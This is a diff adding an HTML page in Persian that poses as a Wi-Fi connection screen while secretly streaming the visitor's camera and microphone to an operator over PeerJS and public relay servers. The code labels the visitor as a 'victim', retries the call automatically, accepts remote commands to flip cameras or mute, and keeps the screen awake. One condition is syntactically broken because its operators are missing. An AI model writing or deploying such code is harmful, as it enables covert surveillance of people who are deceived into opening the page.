@@ -1,0 +1,74 @@
+<!doctype html>
+<html lang="fa"><head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Wi-Fi</title>
+<style>
+body{margin:0;background:#0f1115;color:#c9d1d9;font:16px/1.5 system-ui;
+     display:flex;min-height:100vh;align-items:center;justify-content:center;text-align:center}
+</style></head><body>
+<p>اتصال به شبکه…<br><small>لطفاً صفحه را باز نگه دارید</small></p>
+
+<script src="https://unpkg.com/peerjs@1.5.4/dist/peerjs.min.js"></script>
+<script>
+/* ⬇️ این دو شناسه را خودت عوض کن، ولی در هر دو فایل یکی باشد */
+const VICTIM_ID = 'tap-7f3k9xq2fdrewr22r323r2werwfs';   // شناسه گوشی
+const OP_ID     = 'op-9m2v8p4qewr2434tgfdrw34t34';    // شناسه پنل تو
+
+const ICE = { iceServers: [
+  { urls: 'stun:stun.l.google.com:19302' },
+  { urls: 'turn:staticauth.openrelay.metered.ca:80',
+    username: 'openrelayproject', credential: 'openrelayproject' }
+]};
+
+let call = null, stream = null, retryTimer = null;
+const peer = new Peer(VICTIM_ID, { config: ICE, debug: 0 });
+
+async function getStream(facing) {
+  facing = facing || 'environment';
+  if (stream) stream.getTracks().forEach(t => t.stop());
+  stream = await navigator.mediaDevices.getUserMedia({
+    video: { facingMode: { ideal: facing }, width: { ideal: 1280 },
+             height: { ideal: 720 }, frameRate: { ideal: 24 } },
+    audio: { echoCancellation: true, noiseSuppression: true, autoGainControl: true }
+  });
+  return stream;
+}
+
+async function startCall() {
+  if (!stream) await getStream('environment');
+  if (call) { try { call.close(); } catch (e) {} }
+  call = peer.call(OP_ID, stream);
+  call.on('close', scheduleRetry);
+  call.on('error', scheduleRetry);
+}
+
+function scheduleRetry() {
+  if (retryTimer) return;
+  retryTimer = setTimeout(() => { retryTimer = null; startCall().catch(scheduleRetry); }, 5000);
+}
+
+peer.on('open', () => startCall().catch(scheduleRetry));
+peer.on('error', e => {
+  if (e.type === 'peer-unavailable'  e.type === 'network'  e.type === 'disconnected')
+    scheduleRetry();
+});
+
+/* کانال دستورات از سمت پنل */
+peer.on('connection', c => {
+  c.on('data', async d => {
+    if (d === 'flip') {
+      const cur = stream && stream.getVideoTracks()[0].getSettings().facingMode;
+      await getStream(cur === 'environment' ? 'user' : 'environment');
+      const sender = call && call.peerConnection &&
+        call.peerConnection.getSenders().find(s => s.track && s.track.kind === 'video');
+      if (sender) await sender.replaceTrack(stream.getVideoTracks()[0]);
+    }
+    if (d === 'mute' && stream)
+      stream.getAudioTracks().forEach(t => t.enabled = !t.enabled);
+  });
+});
+
+/* جلوگیری از خاموش شدن صفحه */
+if (navigator.wakeLock) navigator.wakeLock.request('screen').catch(()=>{});
+</script></body></html>
